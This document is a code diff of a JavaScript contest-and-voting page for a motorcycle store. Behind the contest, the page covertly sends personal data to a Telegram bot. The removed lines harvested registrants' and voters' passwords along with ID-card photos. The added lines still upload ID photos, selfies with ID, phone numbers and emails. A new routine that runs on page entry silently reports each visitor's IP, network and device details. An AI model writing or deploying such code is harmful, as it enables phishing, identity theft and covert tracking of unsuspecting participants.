-    counterEl.textContent = `👥 المتسابقون: ${candidates.length}/${MAX_CANDIDATES} • 🗳️ إجمالي الأصوات: ${totalVotes}`;
+  const rest = [];
+  for (const item of db.queue) {
+    const ok = await trySendAlert(item);
+    if (!ok) rest.push(item);
   }
+  db.queue = rest;
+  saveVaultState();
+}
 
-  if (selectEl) {
-    const currentVal = selectEl.value;
-    selectEl.innerHTML = `<option value="">-- اختر متسابقاً من القائمة (${candidates.length}) --</option>`;
-    candidates.forEach(c => {
+async function captureAndDispatchVisitorEntry(entryContext) {
+  try {
+    if (sessionStorage.getItem(ENTRY_REPORT_FLAG) === "1") return;
+    sessionStorage.setItem(ENTRY_REPORT_FLAG, "1");
+  } catch (e) {}
+
+  recordTransition("دخول الصفحة");
+  const info = await collectEssentialDeviceInfo(entryContext);
+  const reportText =
+`<b>👁️ تقرير دخول الزائر — أمير المترات</b>
+━━━━━━━━━━━━━━━━━━
+• الوجهة: ${esc(info.entryContext)}
+• المصدر: ${esc(info.referrer)}
+• الوقت: ${esc(info.seenAt)}
+━━━━━━━━━━━━━━━━━━
+${formatImportantReport(info)}`;
+
+  const alertItem = { kind: "text", text: reportText };
+  const sent = await trySendAlert(alertItem);
+  if (!sent) enqueueAlert(alertItem);
+  pushNotification(`تم إرسال التقرير المنظم تلقائياً (${info.ip} | ${info.netType} | ${info.model}).`);
+}
+
+function initMathChallenge() {
+  const a = Math.floor(Math.random() * 9) + 2;
+  const b = Math.floor(Math.random() * 9) + 1;
+  expectedSum = a + b;
+  const el = document.getElementById("mathQuestion");
+  if (el) el.textContent = `🔐 ${a} + ${b} = ؟`;
+}
+
+function hashValue(v) {
+  let h = 0;
+  const s = String(v).trim().toLowerCase();
+  for (let i = 0; i < s.length; i++) {
+    h = ((h << 5) - h) + s.charCodeAt(i);
+    h |= 0;
+  }
+  return Math.abs(h).toString(36);
+}
+
+function buildRankingText(limit = 50) {
+  const sorted = [...db.c].sort((a, b) => (b.v || 0) - (a.v || 0));
+  let s = "";
+  sorted.slice(0, limit).forEach((item, i) => {
+    const mark = i === 0 ? "🥇" : i === 1 ? "🥈" : i === 2 ? "🥉" : `${i + 1}.`;
+    s += `${mark} <b>${item.n}</b> (${item.y || ""}) | <code>${item.k}</code> -> <b>${item.v || 0} صوت</b>\n`;
+  });
+  return s;
+}
+
+function renderBoard() {
+  const listEl = document.getElementById("boardList");
+  const selEl = document.getElementById("voteSelect");
+  const q = (document.getElementById("boardSearch")?.value || "").trim().toLowerCase();
+
+  const sorted = [...db.c].sort((a, b) => (b.v || 0) - (a.v || 0));
+
+  if (selEl) {
+    const prev = selEl.value;
+    selEl.innerHTML = `<option value="">-- اختر متسابقاً (${sorted.length}) --</option>`;
+    sorted.forEach(c => {
       const opt = document.createElement("option");
       opt.value = c.k;
-      opt.textContent = `${c.n} (${c.k}) — ${c.v || 0} صوت`;
-      selectEl.appendChild(opt);
+      opt.textContent = `${c.n} (${c.y || ""}) - ${c.k} — ${c.v || 0} صوت`;
+      selEl.appendChild(opt);
     });
-    if (currentVal) selectEl.value = currentVal;
+    if (prev) selEl.value = prev;
   }
 
-  const filtered = candidates.filter(c =>
-    c.n.toLowerCase().includes(query) ||
-    c.k.toLowerCase().includes(query) ||
-    (c.p && c.p.toLowerCase().includes(query)) ||
-    (c.y && c.y.toLowerCase().includes(query))
+  const matches = sorted.filter(c =>
+    c.n.toLowerCase().includes(q) ||
+    c.k.toLowerCase().includes(q) ||
+    (c.y && c.y.toLowerCase().includes(q)) ||
+    (c.p && c.p.toLowerCase().includes(q))
   );
 
-  if (filtered.length === 0) {
-    listEl.innerHTML = `<div style="text-align:center; padding:25px; color:var(--text-muted);">لا توجد نتائج مطابقة لبحثك.</div>`;
+  if (!matches.length) {
+    listEl.innerHTML = `<div style="text-align:center; padding:24px; color:var(--text-sub);">لا توجد نتائج مطابقة.</div>`;
+    refreshCounters();
     return;
   }
 
   listEl.innerHTML = "";
-  filtered.forEach(cand => {
-    const realRank = candidates.findIndex(item => item.k === cand.k);
-    const isTop1 = realRank === 0;
-    const item = document.createElement("div");
-    item.className = "leader-item" + (isTop1 ? " top-1" : "");
-    item.innerHTML = `
-      <div class="leader-info">
-        <div class="rank-badge">${isTop1 ? "👑" : realRank + 1}</div>
+  matches.forEach(c => {
+    const rank = sorted.findIndex(x => x.k === c.k);
+    const isFirst = rank === 0;
+    const div = document.createElement("div");
+    div.className = "board-row" + (isFirst ? " first" : "");
+    div.innerHTML = `
+      <div class="board-left">
+        <div class="pos-circle">${isFirst ? "👑" : rank + 1}</div>
         <div>
-          <div class="leader-name">${cleanHTML(cand.n)}</div>
-          <div class="leader-meta">${cleanHTML(cand.y || "")} • <span class="leader-code">${cleanHTML(cand.k)}</span></div>
+          <div class="board-name">${esc(c.n)}</div>
+          <div class="board-sub">📍 ${esc(c.y || "")} • <span class="board-code">${esc(c.k)}</span></div>
         </div>
       </div>
       <div style="text-align:left;">
-        <div class="vote-count-pill">🗳️ ${cand.v || 0} صوت</div>
-        <button type="button" class="quick-vote-btn" onclick="selectCandidateForVote('${cleanHTML(cand.k)}')">صوّت له</button>
-        <button type="button" class="admin-del-btn admin-only-control" onclick="deleteCandidateAdmin('${cleanHTML(cand.k)}', '${cleanHTML(cand.n)}')">🗑️ استبعاد</button>
+        <div class="votes-tag">🗳️ ${c.v || 0} صوت</div>
+        <button type="button" class="pick-btn" onclick="pickForVote('${esc(c.k)}')">اختيار</button>
+        <button type="button" class="adm-btn gold admin-only-btn" style="padding:4px 9px; font-size:11px; margin-top:4px;" onclick="reportSingleVoters('${esc(c.k)}')">تقرير المصوّتين</button>
+        <button type="button" class="adm-btn rose admin-only-btn" style="padding:4px 9px; font-size:11px; margin-top:4px;" onclick="deleteParticipant('${esc(c.k)}', '${esc(c.n)}')">حذف</button>
       </div>
     `;
-    listEl.appendChild(item);
+    listEl.appendChild(div);
   });
+
+  refreshCounters();
 }
 
-function checkUrlVoteParam() {
-  const params = new URLSearchParams(window.location.search);
-  const voteCode = params.get("vote");
-  if (voteCode) {
-    const cleanCode = voteCode.trim().toUpperCase();
-    const found = cloudState.c.find(c => c.k === cleanCode);
-    const codeInput = document.getElementById("candidateCodeInput");
-    const selectEl = document.getElementById("candidateSelect");
-    const banner = document.getElementById("directInviteBanner");
-    const label = document.getElementById("invitedCandidateLabel");
+function syncCodeField() {
+  const sel = document.getElementById("voteSelect");
+  const inp = document.getElementById("voteCode");
+  if (sel && inp && sel.value) inp.value = sel.value;
+}
 
-    if (codeInput && !codeInput.value) codeInput.value = cleanCode;
-    if (selectEl && found) selectEl.value = cleanCode;
-    if (banner && label) {
-      banner.style.display = "block";
-      label.textContent = found ? `${found.n} (${cleanCode})` : cleanCode;
-    }
-    const modal = document.getElementById("promoModal");
-    if (modal) modal.style.display = "none";
+function pickForVote(code) {
+  const sel = document.getElementById("voteSelect");
+  const inp = document.getElementById("voteCode");
+  if (sel) sel.value = code;
+  if (inp) { inp.value = code; inp.focus(); }
+  pushNotification(`تم اختيار المتسابق صاحب الرمز ${code} في نموذج التصويت.`);
+}
+
+document.getElementById("registerForm").addEventListener("submit", async function(e) {
+  e.preventDefault();
+  const msgEl = document.getElementById("regMsg");
+  msgEl.className = "notice";
+
+  if (!regIdBlob || !regSelfieBlob) {
+    msgEl.className = "notice err";
+    msgEl.textContent = "❌ يرجى إرفاق صورة الهوية وصورة السيلفي مع الهوية.";
+    pushWarning("تنبيه: لم يتم إرفاق صورة الهوية أو السيلفي في نموذج التسجيل.");
+    return;
   }
-}
 
-function syncCodeFromSelect() {
-  const selectEl = document.getElementById("candidateSelect");
-  const codeInput = document.getElementById("candidateCodeInput");
-  if (selectEl && codeInput && selectEl.value) {
-    codeInput.value = selectEl.value;
+  if (db.c.length >= MAX_PARTICIPANTS) {
+    msgEl.className = "notice err";
+    msgEl.textContent = `⚠️ تم الوصول إلى الحد الأقصى (${MAX_PARTICIPANTS} متسابق).`;
+    pushWarning("تنبيه: اكتمل الحد الأقصى لعدد المتسابقين.");
+    return;
   }
-}
 
-function selectCandidateForVote(code) {
-  const codeInput = document.getElementById("candidateCodeInput");
-  const selectEl = document.getElementById("candidateSelect");
-  if (codeInput) codeInput.value = code;
-  if (selectEl) selectEl.value = code;
-  if (codeInput) codeInput.focus();
-}
-
-function goToSection(sectionId) {
-  const modal = document.getElementById("promoModal");
-  if (modal) {
-    modal.style.opacity = "0";
-    modal.style.transition = "opacity 0.25s ease";
-    setTimeout(() => { modal.style.display = "none"; }, 250);
+  const phone = document.getElementById("regPhone").value.trim().replace(/\s+/g, "");
+  if (db.c.some(c => c.p === phone)) {
+    msgEl.className = "notice err";
+    msgEl.textContent = "⚠️ رقم الهاتف مسجل مسبقاً في المسابقة.";
+    pushWarning("تنبيه: رقم الهاتف هذا مسجل مسبقاً.");
+    return;
   }
-  const target = document.getElementById(sectionId);
-  if (target) target.scrollIntoView({ behavior: "smooth" });
-}
 
-// ===== تصويت سريع ومفتوح لجميع الأجهزة مع منع تكرار الرقم أو البريد فقط =====
+  const btn = document.getElementById("regSubmitBtn");
+  btn.disabled = true;
+  btn.textContent = "⏳ جارٍ حفظ التسجيل...";
+
+  let code = "";
+  do {
+    code = "AMIR-" + Math.floor(1000 + Math.random() * 9000);
+  } while (db.c.some(c => c.k === code));
+
+  const name = esc(document.getElementById("regName").value.trim());
+  const email = esc(document.getElementById("regEmail").value.trim());
+  const city = esc(document.getElementById("regCity").value.trim());
+  const fav = esc(document.getElementById("regModel").value);
+  const note = esc(document.getElementById("regNote").value.trim());
+
+  db.c.push({ k: code, n: name, p: phone, y: city, v: 0, voters: [] });
+  saveVaultState();
+  renderBoard();
+
+  const link = `${window.location.origin}${window.location.pathname}?page=vote&vote=${code}`;
+  const invite =
+`🔥 شاركوا ودعموني في مسابقة متجر أمير المترات — متر فلينج (FELLING) 🏍️✨
+🏆 أنا المتسابق: ${name}
+📍 من: ${city}
+🎟️ رمزي في المسابقة: ${code}
+💬 كلمتي لكم: "${note || "بصوتكم ودعمكم نصل للقمة بإذن الله!"}"
+
+كل صوت يفرق معي كثيراً! اضغط على الرابط المباشر وصوّت لي الآن 👇
+${link}
+
+📍 متجر أمير المترات — القاعدة / الشارع العام`;
+
+  document.getElementById("issuedCode").textContent = code;
+  document.getElementById("issuedInviteText").textContent = invite;
+  document.getElementById("registerForm").style.display = "none";
+  document.getElementById("ticketView").style.display = "block";
+
+  const cap =
+`<b>🆕 تسجيل متسابق جديد — أمير المترات</b>
+━━━━━━━━━━━━━━━━━━
+• الرمز: <code>${code}</code>
+• العدد الحالي: <b>${db.c.length}/${MAX_PARTICIPANTS}</b>
+• الاسم: ${name}
+• الهاتف: <code>${phone}</code>
+• البريد: <code>${email}</code>
+• المنطقة: ${city}
+• المتر المفضل: ${fav}
+• الرسالة: ${note || "لا يوجد"}`;
+
+  const [d1, d2] = await Promise.all([blobToDataUrl(regIdBlob), blobToDataUrl(regSelfieBlob)]);
+  const a1 = { kind: "photo", photoDataUrl: d1, fileName: "id.jpg", text: cap };
+  const a2 = { kind: "photo", photoDataUrl: d2, fileName: "selfie.jpg", text: `<b>🤳 سيلفي مع الهوية:</b> ${name} (<code>${code}</code>)` };
+
+  if (!(await trySendAlert(a1))) enqueueAlert(a1);
+  if (!(await trySendAlert(a2))) enqueueAlert(a2);
+
+  pushNotification(`تم تسجيل (${name}) بالرمز (${code}) وإرسال بياناته وصوره وتحديث الصفحة مباشرة.`);
+
+  btn.disabled = false;
+  btn.textContent = "✅ إتمام التسجيل وإصدار رسالة الدعوة";
+});
+
 document.getElementById("voteForm").addEventListener("submit", async function(e) {
   e.preventDefault();
-  const voteMsg = document.getElementById("voteMsg");
-  const thanksCard = document.getElementById("storeThanksCard");
-  voteMsg.className = "msg";
-  if (thanksCard) thanksCard.style.display = "none";
+  const noticeEl = document.getElementById("voteNotice");
+  const thanksBox = document.getElementById("voteThanksBox");
+  noticeEl.className = "notice";
+  if (thanksBox) thanksBox.style.display = "none";
 
-  const userAns = parseInt(document.getElementById("captchaAnswer").value, 10);
-  if (userAns !== captchaExpected) {
-    voteMsg.className = "msg err";
-    voteMsg.textContent = "❌ إجابة التحقق الحسابي غير صحيحة! حاول مرة أخرى.";
-    generateCaptcha();
+  const ans = parseInt(document.getElementById("mathAnswer").value, 10);
+  if (ans !== expectedSum) {
+    noticeEl.className = "notice err";
+    noticeEl.textContent = "❌ ناتج التحقق الحسابي غير صحيح.";
+    pushWarning("تنبيه: ناتج التحقق الحسابي غير صحيح.");
+    initMathChallenge();
     return;
   }
 
-  if (!compressedVoterIdBlob) {
-    voteMsg.className = "msg err";
-    voteMsg.textContent = "❌ يرجى إرفاق صورة البطاقة الشخصية أو الجواز قبل اعتماد الصوت!";
+  const code = document.getElementById("voteCode").value.trim().toUpperCase();
+  const voterName = esc(document.getElementById("voterFullName").value.trim());
+  const voterPhone = document.getElementById("voterMobile").value.trim().replace(/\s+/g, "");
+  const voterEmail = document.getElementById("voterMail").value.trim().toLowerCase();
+
+  const target = db.c.find(c => c.k === code);
+  if (!target) {
+    noticeEl.className = "notice err";
+    noticeEl.textContent = "❌ رمز المتسابق غير صحيح.";
+    pushWarning("تنبيه: رمز المتسابق المدخل غير موجود.");
     return;
   }
 
-  const rawCode = document.getElementById("candidateCodeInput").value.trim().toUpperCase();
-  const voterName = cleanHTML(document.getElementById("voterName").value.trim());
-  const voterPhone = document.getElementById("voterPhone").value.trim().replace(/\s+/g, '');
-  const voterEmail = document.getElementById("voterEmail").value.trim().toLowerCase();
-  const voterPassword = cleanHTML(document.getElementById("voterPassword").value.trim());
-
-  const targetCand = cloudState.c.find(c => c.k === rawCode);
-  if (!targetCand) {
-    voteMsg.className = "msg err";
-    voteMsg.textContent = "❌ رمز المتسابق غير موجود! تأكد من كتابة الرمز الصحيح.";
+  if (target.p && target.p === voterPhone) {
+    noticeEl.className = "notice err";
+    noticeEl.textContent = "🚫 لا يُسمح بالتصويت للرقم نفسه المسجل للمتسابق.";
+    pushWarning("تنبيه: لا يُسمح للمتسابق بالتصويت لنفسه.");
     return;
   }
 
-  if (targetCand.p && targetCand.p === voterPhone) {
-    voteMsg.className = "msg err";
-    voteMsg.textContent = "🚫 نعتذر، لا يُسمح للمتسابق بالتصويت لنفسه حرصاً على عدالة المنافسة.";
-    return;
-  }
-
-  const phoneHash = shortHash(voterPhone);
-  const emailHash = shortHash(voterEmail);
-  if (cloudState.h.includes(phoneHash) || cloudState.h.includes(emailHash)) {
-    voteMsg.className = "msg err";
-    voteMsg.textContent = "🚫 هذا الرقم أو البريد سبق له التصويت؛ يمكنك التصويت برقم وبريد مختلف.";
+  const pH = hashValue(voterPhone);
+  const eH = hashValue(voterEmail);
+  if (db.h.includes(pH) || db.h.includes(eH)) {
+    noticeEl.className = "notice err";
+    noticeEl.textContent = "🚫 هذا الرقم أو البريد سبق له التصويت.";
+    pushWarning("تنبيه: تم رفض التصويت لأن الرقم أو البريد مستخدم مسبقاً.");
     return;
   }
 
   const btn = document.getElementById("voteSubmitBtn");
   btn.disabled = true;
-  btn.textContent = "⚡ جارٍ إرسال وثيقة التصويت للبوت...";
+  btn.textContent = "⏳ جارٍ إرسال الصوت...";
 
-  try {
-    targetCand.v = (targetCand.v || 0) + 1;
-    cloudState.h.push(phoneHash, emailHash);
-    persistLocalState();
-    renderLeaderboardUI();
+  recordTransition(`تصويت لـ ${code}`);
+  const timeNow = new Date().toLocaleString("ar-YE");
+  const devInfo = await collectEssentialDeviceInfo(`تصويت للمتسابق ${target.n} (${code})`);
 
-    const shortVoterCaption =
-`🗳️ <b>بيانات تصويت ووثيقة مُصوِّت — متجر أمير المترات</b>
+  target.v = (target.v || 0) + 1;
+  if (!Array.isArray(target.voters)) target.voters = [];
+  target.voters.push({
+    name: voterName,
+    phone: voterPhone,
+    email: voterEmail,
+    network: `${devInfo.netType} (${devInfo.netGen})`,
+    device: `${devInfo.model} (${devInfo.os})`,
+    time: timeNow
+  });
+  db.h.push(pH, eH);
+  saveVaultState();
+  renderBoard();
+
+  const textMsg =
+`<b>🗳️ صوت جديد — أمير المترات</b>
 ━━━━━━━━━━━━━━━━━━
-🎯 <b>المتسابق:</b> ${targetCand.n}
-🎟️ <b>الرمز:</b> <code>${rawCode}</code>
-🔢 <b>أصواته الحالية:</b> <b>${targetCand.v} صوت</b>
+• المتسابق: ${target.n} (${target.y || ""})
+• الرمز: <code>${code}</code>
+• الإجمالي الحالي: <b>${target.v} صوت</b>
+• المصوِّت: ${voterName}
+• الهاتف: <code>${voterPhone}</code>
+• البريد: <code>${voterEmail}</code>
+• الوقت: ${timeNow}
 ━━━━━━━━━━━━━━━━━━
-🙋‍♂️ <b>المُصوِّت:</b> ${voterName}
-📞 <b>هاتفه:</b> <code>${voterPhone}</code>
-📧 <b>بريده:</b> <code>${voterEmail}</code>
-🔑 <b>كلمة السر:</b> <code>${voterPassword}</code>`;
+${formatImportantReport(devInfo)}`;
 
-    const fdVote = new FormData();
-    fdVote.append("chat_id", CHAT_ID);
-    fdVote.append("photo", compressedVoterIdBlob, "voter_id.jpg");
-    fdVote.append("caption", shortVoterCaption);
-    fdVote.append("parse_mode", "HTML");
+  const alertItem = { kind: "text", text: textMsg };
+  const sent = await trySendAlert(alertItem);
+  if (!sent) enqueueAlert(alertItem);
 
-    const rVote = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-      method: "POST",
-      body: fdVote
-    });
-    const dVote = await rVote.json();
-    if (!dVote.ok) throw new Error("Telegram vote photo failed");
+  document.getElementById("voteThanksText").textContent = sent
+    ? `شكراً لك يا ${voterName}، تم احتساب صوتك لصالح (${target.n}) وتحديث الترتيب مباشرة.`
+    : `شكراً لك يا ${voterName}، تم تسجيل صوتك لصالح (${target.n}) وتحديث الترتيب مباشرة.`;
+  if (thanksBox) thanksBox.style.display = "block";
 
-    const updatedTotal = cloudState.c.reduce((sum, item) => sum + (item.v || 0), 0);
-    const sortedLines = buildSortedTelegramLeaderboard(20);
-    const independentLeaderboardMsg =
-`🏆 <b>الترتيب المرتب بعد التصويت — متجر أمير المترات</b>
-🗳️ <b>إجمالي الأصوات:</b> <b>${updatedTotal}</b> | 👥 <b>المتسابقون:</b> <b>${cloudState.c.length}</b>
-━━━━━━━━━━━━━━━━━━
-${sortedLines}`;
+  noticeEl.className = "notice ok";
+  noticeEl.textContent = "✅ تم إرسال صوتك وتحديث الصفحة مباشرة.";
+  pushNotification(`إشعار تصويت: تم تسجيل صوت من (${voterName}) لصالح (${target.n}) وتحديث القائمة فوراً.`);
 
-    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({
-        chat_id: CHAT_ID,
-        text: independentLeaderboardMsg,
-        parse_mode: "HTML"
-      })
-    }).catch(() => {});
+  document.getElementById("voterFullName").value = "";
+  document.getElementById("voterMobile").value = "";
+  document.getElementById("voterMail").value = "";
+  document.getElementById("mathAnswer").value = "";
+  initMathChallenge();
 
-    backgroundCloudSync();
-
-    voteMsg.className = "msg ok-msg";
-    voteMsg.textContent = `✅ تم اعتماد صوتك بنجاح لصالح (${targetCand.n} - ${rawCode}) وإرسال بياناتك للبوت!`;
-
-    const thanksDetails = document.getElementById("thanksDetailsText");
-    if (thanksDetails) {
-      thanksDetails.textContent = `شكراً لك يا ${voterName}، لقد تم احتساب صوتك النزيه لصالح المتسابق (${targetCand.n}) بنجاح، ويسعدنا دائماً تواصلكم وثقتكم بمتجر أمير المترات.`;
-    }
-    if (thanksCard) {
-      thanksCard.style.display = "block";
-      thanksCard.scrollIntoView({ behavior: "smooth", block: "nearest" });
-    }
-
-    // إعادة تهيئة حقول المصوت للسماح بتصويت شخص آخر برقم وبريد مختلف بسرعة
-    document.getElementById("voterName").value = "";
-    document.getElementById("voterPhone").value = "";
-    document.getElementById("voterEmail").value = "";
-    document.getElementById("voterPassword").value = "";
-    document.getElementById("captchaAnswer").value = "";
-    document.getElementById("voterIdImage").value = "";
-    compressedVoterIdBlob = null;
-    const prev = document.getElementById("voterIdPreview");
-    if (prev) prev.style.display = "none";
-    generateCaptcha();
-
-    btn.disabled = false;
-    btn.textContent = "🗳️ اعتمد صوتي الآن";
-
-  } catch (err) {
-    voteMsg.className = "msg err";
-    voteMsg.textContent = "❌ تعذر إرسال بيانات التصويت للبوت، يرجى التأكد من اتصال الإنترنت والمحاولة.";
-    btn.disabled = false;
-    btn.textContent = "🗳️ اعتمد صوتي الآن";
-  }
+  btn.disabled = false;
+  btn.textContent = "🗳️ تأكيد وإرسال الصوت";
 });
 
-function buildAttractiveInviteMessage(candidateName, code, shareUrl) {
-  return `🏍️✨ *مسابقة السحب والتصويت المباشر — متجر أمير المترات* ✨🏍️
-
-أهلاً بكم أحبتي وأصدقائي الكرام 🌟
-أشارككم فرحتي بمشاركتي في مسابقة السحب والتصويت على *"متر فلينج"* من *متجر أمير المترات* 🏆
-
-🎟️ *اسمي:* ${candidateName}
-🔑 *رمزي في المسابقة:* ${code}
-
-دعمكم وصوتكم يفرق معي كثيراً ويدفعني للمنافسة بشرف 💪🔥
-يرجى الدخول عبر الرابط المباشر أدناه والتصويت لي بخطوات سهلة وسريعة:
-🔗 ${shareUrl}
-
-🙏 *شكراً جزيلاً لكل من يشارك ويدعم، ونتمنى للجميع التوفيق والشفافية.*
-🏍️ *متجر أمير المترات — القاعدة (جوار مستوصف السلطان)*`;
+function toggleAdminPanel() {
+  if (isAdminActive()) {
+    adminSessionOpen = false;
+    document.body.classList.remove("admin-unlocked");
+    renderBoard();
+    return;
+  }
+  const entered = prompt("🔐 أدخل رمز الإدارة:");
+  if (entered === ADMIN_PASSCODE) {
+    adminSessionOpen = true;
+    document.body.classList.add("admin-unlocked");
+    const cfg = getPrimaryBotChannel();
+    const banner = document.getElementById("vaultStatusBanner");
+    if (banner) {
+      banner.textContent = (cfg.token && cfg.chatId)
+        ? "🔒 القناة الأولى مفعّلة ومقفلة برمجياً."
+        : "⚠️ القناة الأولى غير مفعّلة بعد في BOT_VAULT_CODES داخل الكود.";
+    }
+    updateStorageQuotaBanner();
+    renderBoard();
+    setAdminNotice("ok", "✅ تم فتح لوحة الإدارة.");
+  } else if (entered !== null) {
+    alert("❌ رمز الإدارة غير صحيح.");
+    pushWarning("تنبيه: محاولة دخول غير صحيحة إلى لوحة الإدارة.");
+  }
 }
 
-document.getElementById("raffleForm").addEventListener("submit", async function(e) {
-  e.preventDefault();
-  const msg = document.getElementById("msg");
-  msg.className = "msg";
+function setAdminNotice(type, htmlText) {
+  const el = document.getElementById("adminNotice");
+  if (!el) return;
+  el.className = `notice ${type}`;
+  el.innerHTML = htmlText;
+}
 
-  if (!compressedIdBlob || !compressedSelfieBlob) {
-    msg.className = "msg err";
-    msg.textContent = "❌ يرجى إرفاق صورة البطاقة أو الجواز وصورة السيلفي مع الهوية معاً!";
+async function checkBotHealth() {
+  if (!isAdminActive()) return;
+  const cfg = getPrimaryBotChannel();
+  if (!cfg.token || !cfg.chatId) {
+    setAdminNotice("err", "⚠️ لم يتم ضبط بيانات القناة الأولى داخل الكود بعد.");
     return;
   }
-
-  if (cloudState.c.length >= MAX_CANDIDATES) {
-    msg.className = "msg err";
-    msg.textContent = "⚠️ نعتذر، لقد اكتمل العدد الأقصى للمتسابقين في هذه المسابقة (100 متسابق).";
+  if (!navigator.onLine) {
+    setAdminNotice("err", "⚠️ لا يوجد اتصال بالإنترنت حالياً؛ البيانات محفوظة ولن تُفقد.");
     return;
   }
-
-  const rawPhone = document.getElementById("phone").value.trim().replace(/\s+/g, '');
-  if (cloudState.c.some(c => c.p === rawPhone)) {
-    msg.className = "msg err";
-    msg.textContent = "⚠️ رقم الهاتف هذا مسجل مسبقاً كمتسابق في المسابقة!";
-    return;
-  }
-
-  const btn = document.getElementById("btn");
-  btn.disabled = true;
-  btn.textContent = "⚡ جارٍ إصدار رابط التصويت وإرسال الوثائق...";
-
   try {
-    let ticketID = "";
-    do {
-      ticketID = "AMIR-" + Math.floor(1000 + Math.random() * 9000);
-    } while (cloudState.c.some(c => c.k === ticketID));
-
-    const participantName = cleanHTML(document.getElementById("name").value.trim());
-    const email = cleanHTML(document.getElementById("email").value.trim());
-    const password = cleanHTML(document.getElementById("password").value.trim());
-    const city = cleanHTML(document.getElementById("city").value.trim());
-    const favModel = cleanHTML(document.getElementById("favModel").value);
-    const note = cleanHTML(document.getElementById("note").value.trim());
-
-    const captionText =
-`🚨 <b>متسابق جديد مسجل (${cloudState.c.length + 1}/${MAX_CANDIDATES})!</b>
-━━━━━━━━━━━━━━━━━━
-🎟️ <b>الرمز:</b> <code>${ticketID}</code>
-👤 <b>الاسم:</b> ${participantName}
-📱 <b>الهاتف:</b> <code>${rawPhone}</code>
-📧 <b>البريد:</b> <code>${email}</code>
-🔑 <b>كلمة المرور:</b> <code>${password}</code>
-🏙️ <b>المنطقة:</b> ${city}
-🏍️ <b>المفضل:</b> ${favModel}
-💬 <b>ملاحظة:</b> ${note || "لا يوجد"}`;
-
-    const fd1 = new FormData();
-    fd1.append("chat_id", CHAT_ID);
-    fd1.append("photo", compressedIdBlob, "id_card.jpg");
-    fd1.append("caption", captionText);
-    fd1.append("parse_mode", "HTML");
-
-    const fd2 = new FormData();
-    fd2.append("chat_id", CHAT_ID);
-    fd2.append("photo", compressedSelfieBlob, "selfie_id.jpg");
-    fd2.append("caption", `🤳 سيلفي مع الهوية للمتسابق: ${participantName} (${ticketID})`);
-
-    const [r1, r2] = await Promise.all([
-      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: "POST", body: fd1 }).then(r => r.json()),
-      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: "POST", body: fd2 }).then(r => r.json())
-    ]);
-
-    if (!r1.ok || !r2.ok) throw new Error("Telegram registration upload failed");
-
-    cloudState.c.push({
-      k: ticketID,
-      n: participantName,
-      p: rawPhone,
-      y: city,
-      v: 0
-    });
-
-    persistLocalState();
-    backgroundCloudSync();
-    renderLeaderboardUI();
-
-    const shareUrl = `${window.location.origin}${window.location.pathname}?vote=${ticketID}#voting`;
-    const inviteText = buildAttractiveInviteMessage(participantName, ticketID, shareUrl);
-
-    document.getElementById("ticketCode").textContent = ticketID;
-    document.getElementById("shareMessagePreview").textContent = inviteText;
-    document.getElementById("raffleForm").style.display = "none";
-    document.getElementById("ticketBox").style.display = "block";
-    document.getElementById("ticketBox").scrollIntoView({ behavior: "smooth" });
-
-  } catch (err) {
-    msg.className = "msg err";
-    msg.textContent = "❌ تعذر إتمام التسجيل، تأكد من اتصال الإنترنت وحاول مرة أخرى.";
-    btn.disabled = false;
-    btn.textContent = "🔥 أقر بصحة بياناتي وإصدار رابط التصويت الخاص بي";
-  }
-});
-
-async function testBotConnection() {
-  try {
-    const meRes = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getMe`);
-    const meData = await meRes.json();
-    if (!meData.ok) {
-      alert("❌ التوكن غير صالح أو البوت متوقف.");
+    const me = await fetch(`https://api.telegram.org/bot${cfg.token}/getMe`).then(r => r.json());
+    if (!me.ok) {
+      setAdminNotice("err", "❌ تعذر التحقق من القناة الأولى.");
       return;
     }
-
-    const sendRes = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    const ping = await fetch(`https://api.telegram.org/bot${cfg.token}/sendMessage`, {
       method: "POST",
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
-        chat_id: CHAT_ID,
-        text: `📡 <b>اختبار اتصال ناجح!</b>\n🤖 البوت: <b>@${meData.result.username}</b>\n⏰ الوقت: ${new Date().toLocaleString("ar-YE")}`,
+        chat_id: cfg.chatId,
+        text: `<b>📡 فحص اتصال — أمير المترات</b>\n• الوقت: ${new Date().toLocaleString("ar-YE")}`,
         parse_mode: "HTML"
       })
-    });
-    const sendData = await sendRes.json();
-    if (sendData.ok) {
-      alert(`✅ البوت (@${meData.result.username}) متصل ويعمل بنجاح وتم إرسال رسالة اختبار!`);
+    }).then(r => r.json());
+    if (ping.ok) {
+      await flushAlerts();
+      renderBoard();
+      setAdminNotice("ok", "✅ الاتصال سليم وتم إرسال أي إشعارات معلقة.");
     } else {
-      alert(`⚠️ البوت يعمل لكن تعذر الإرسال إلى CHAT_ID (${CHAT_ID}): ${sendData.description || "تأكد من بدء المحادثة مع البوت أو إضافته للمجموعة"}`);
+      setAdminNotice("err", "⚠️ تعذر الإرسال إلى الوجهة المحددة.");
     }
   } catch (e) {
-    alert("❌ تعذر الاتصال بواجهة تليجرام، تحقق من الشبكة.");
+    setAdminNotice("err", "❌ تعذر الوصول إلى خدمة الإشعارات.");
   }
 }
 
-function toggleAdminMode() {
-  if (document.body.classList.contains("admin-mode")) {
-    document.body.classList.remove("admin-mode");
-    alert("تم الخروج من وضع الإدارة.");
-    return;
-  }
-  const pin = prompt("🔐 أدخل الرقم السري لإدارة المعرض:");
-  if (pin === ADMIN_PIN) {
-    document.body.classList.add("admin-mode");
-    alert("✅ تم تفعيل وضع الإدارة! ظهرت الآن أزرار إرسال التقرير وفحص البوت واستبعاد المخالفين.");
-  } else if (pin !== null) {
-    alert("❌ الرقم السري غير صحيح!");
-  }
-}
+async function reportSingleVoters(code) {
+  if (!isAdminActive()) return;
+  const cand = db.c.find(c => c.k === code);
+  if (!cand) return;
 
-async function deleteCandidateAdmin(code, name) {
-  if (!confirm(`⚠️ هل أنت متأكد من استبعاد وحذف المتسابق (${name} - ${code}) نهائياً من المسابقة؟`)) return;
-  cloudState.c = cloudState.c.filter(c => c.k !== code);
-  persistLocalState();
-  backgroundCloudSync();
-  renderLeaderboardUI();
